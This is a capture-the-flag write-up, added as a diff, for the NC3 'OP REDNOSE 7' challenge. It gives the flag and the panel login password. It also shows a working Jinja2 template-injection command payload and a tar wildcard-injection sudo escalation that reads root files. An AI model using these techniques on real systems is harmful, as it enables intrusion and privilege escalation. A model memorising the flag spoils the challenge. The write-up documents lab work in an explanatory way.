@@ -1,0 +1,73 @@
+# OP REDNOSE 7: Rootolphs sidste kanetur (id 35, 1000 pts) — solved
+
+**Flag:** `NC3{rootolph_the_rootless_reindeer}`
+
+Uses the same Flight Ops instance as `6: Nisser uden grænser` (id 34), so one instance
+covers both. The flag lives in `/root/flag.txt` on the panel host, so the route is:
+panel login → template injection → `www-data` shell → one `sudo` command as root.
+
+## Step 1: Jinja2 SSTI in the preview
+
+`POST /preview` with form field `draft` renders the text as a Jinja2 template, so
+`{{ 7*7 }}` comes back as `49`. The workshop fields (`recipient_name` and friends) are
+substituted the same way. Command execution through the usual Jinja global:
+
+```
+{{ lipsum.__globals__.os.popen('id').read() }}
+```
+
+gives `uid=33(www-data)`. The response echoes the draft into the textarea *and* renders
+the preview, so take the **last** `<div class="rendered-message">` match, not the first.
+
+Driver: `tools/go/panel`/main.go`, built to `bin/panel`.
+
+```bash
+./bin/panel -host op-rednose-6-nisser-uden-graense-<hash>-ctf.challs.challenges-nc3ctf.dk \
+            -user operator -pass 'Yolka!Sneg!2412' -cmd 'id'
+```
+
+It logs in with a cookie jar, posts the payload as `draft`, and prints the rendered
+preview after unescaping entities.
+
+## Step 2: root through the campaign archive
+
+`sudo -l` as `www-data`:
+
+```
+(root) NOPASSWD: /usr/local/bin/archive-campaigns
+```
+
+and the script is a wildcard-injection classic:
+
+```sh
+#!/bin/sh
+set -eu
+cd /srv/campaigns
+tar -czf /var/backups/campaigns.tar.gz *
+```
+
+`/srv/campaigns` is owned by `www-data`, so two file names there become two tar
+options. tar runs the action through `/bin/sh -c` in that directory, as root, and its
+stdout returns over the same HTTP request:
+
+```bash
+cd /srv/campaigns
+echo 'cat /root/flag.txt' > shell.sh
+touch -- '--checkpoint-action=exec=sh shell.sh'
+: > --checkpoint=1
+sudo -n /usr/local/bin/archive-campaigns
+```
+
+The whole box is Debian 13 with the app in `/app` (`panel.py`, `panel_data.py`,
+`panel_flag.txt`, `templates/`).
+
+## Two details that cost time
+
+- **The exec value must not contain a slash**, because a file name with a slash needs a
+  matching directory. `--checkpoint-action=exec=/tmp/sh` silently creates only a file
+  called `--`. Put the script in `/srv/campaigns` and use `exec=sh shell.sh`.
+- Clean stray files out of `/srv/campaigns` first. Leftovers such as `--x=1` make tar
+  fail with `option '--x=1' is ambiguous; possibilities: '--xattrs' ...`.
+
+`/root/flag.txt` then answers with a Danish debrief and the flag line
+`NC3{rootolph_the_rootless_reindeer}`.
